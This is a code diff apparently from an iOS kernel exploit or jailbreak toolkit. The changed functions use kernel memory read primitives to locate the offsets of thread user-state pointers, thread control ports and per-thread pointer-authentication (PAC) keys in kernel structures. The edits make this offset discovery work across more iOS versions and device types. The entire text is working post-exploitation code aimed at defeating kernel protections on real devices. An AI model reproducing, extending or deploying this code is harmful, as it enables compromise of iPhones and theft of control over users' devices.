@@ -462,12 +462,17 @@ static BOOL RCDynFindAllproc(const RCDemoLayout *layout, uint64_t kernelBase,
 
 // thread_machine_user_state is 0x108 or 0x110 across every iOS 27 table. It
 // points at an arm_saved_state whose flavor is 0x15 (checked by Duo itself)
-// and whose saved stack pointer is 16-byte-aligned userspace. Require one hit.
+// and whose saved stack pointer is 16-byte-aligned userspace. Current kernels
+// can publish the same state pointer at both offsets; that mirror is not an
+// ambiguity. Choose the field defined for the VA width (39-bit A13 uses
+// 0x108, 42-bit targets use 0x110). Two different valid states still fail.
 static BOOL RCDynFindUserStateOffset(uint32_t bits, uint64_t thread,
                                      uint32_t *outOffset)
 {
     const uint32_t candidates[2] = {0x108, 0x110};
-    uint32_t found = 0, count = 0;
+    uint32_t validOffsets[2] = {0};
+    uint64_t validStates[2] = {0};
+    uint32_t count = 0;
     for (unsigned i = 0; i < 2; ++i) {
         uint64_t u = 0;
         if (!RCDynReadCanonicalWord(thread + candidates[i], bits, &u) ||
@@ -478,13 +483,21 @@ static BOOL RCDynFindUserStateOffset(uint32_t bits, uint64_t thread,
             !RCRead(u + 0x100, &sp, sizeof(sp))) continue;
         if (flavor == 0x15 && (sp & 0xf) == 0 && sp >= 0x10000ULL &&
             sp < 0x0000001000000000ULL) {
-            found = candidates[i];
+            validOffsets[count] = candidates[i];
+            validStates[count] = u;
             ++count;
         }
     }
-    if (count != 1) return NO;
-    *outOffset = found;
-    return YES;
+    if (count == 1) {
+        *outOffset = validOffsets[0];
+        return YES;
+    }
+    if (count == 2 && validStates[0] == validStates[1] &&
+        (bits == 39 || bits == 42)) {
+        *outOffset = bits == 39 ? 0x108 : 0x110;
+        return YES;
+    }
+    return NO;
 }
 
 // thread_control_port holds the thread's control ipc_port: io_bits type 13
@@ -498,7 +511,8 @@ static BOOL RCDynFindControlPortOffset(uint32_t bits, uint64_t thread,
     for (uint32_t off = 0x420; off <= 0x470; off += 8) {
         uint64_t port = 0, kobject = 0;
         uint32_t portBits = 0;
-        if (!RCDynReadCanonicalWord(thread + off, bits, &port)) continue;
+        if (!RCDynReadCanonicalWord(thread + off, bits, &port) ||
+            !RCKernelPointer(port, bits)) continue;
         if (!RCRead(port, &portBits, sizeof(portBits)) ||
             !RCDynReadCanonicalWord(port + kobjectOffset, bits, &kobject))
             continue;
@@ -512,10 +526,10 @@ static BOOL RCDynFindControlPortOffset(uint32_t bits, uint64_t thread,
     return YES;
 }
 
-// Per-thread PAC keys appear as the {0, rop_key, jop_key} triple in struct
-// thread, and the 16-byte (rop_key, jop_key) pair is also present in struct
-// task (jinsb inj_discover invariant). Random keys make a second match
-// essentially impossible; still require exactly one hit.
+// Per-thread PAC keys are an adjacent nonzero ROP/JOP pair in struct thread
+// that also appears in struct task (jinsb inj_discover). The word before the
+// pair is not always zero (M1/24A446), so it must not be part of the test.
+// Random keys make a second match essentially impossible; require one hit.
 static BOOL RCDynFindPACKeyOffsets(uint64_t task, uint64_t thread,
                                    uint32_t *outRop, uint32_t *outJop)
 {
@@ -523,13 +537,13 @@ static BOOL RCDynFindPACKeyOffsets(uint64_t task, uint64_t thread,
     if (!RCRead(thread, tb, sizeof(tb)) || !RCRead(task, kb, sizeof(kb)))
         return NO;
     uint32_t found = 0, count = 0;
-    for (uint32_t o = 0x190; o <= 0x220; o += 8) {
-        uint64_t t3[3];
-        memcpy(t3, tb + o - 16, sizeof(t3));
-        if (t3[0] != 0 || !t3[1] || !t3[2] || t3[1] == t3[2]) continue;
+    for (uint32_t o = 0x100; o <= 0x300; o += 8) {
+        uint64_t pair[2] = {0, 0};
+        memcpy(pair, tb + o - 8, sizeof(pair));
+        if (!pair[0] || !pair[1] || pair[0] == pair[1]) continue;
         BOOL hit = NO;
         for (size_t k = 0; k + 16 <= sizeof(kb); k += 8) {
-            if (memcmp(kb + k, &t3[1], 16) == 0) { hit = YES; break; }
+            if (memcmp(kb + k, pair, 16) == 0) { hit = YES; break; }
         }
         if (hit) { found = o; ++count; }
     }
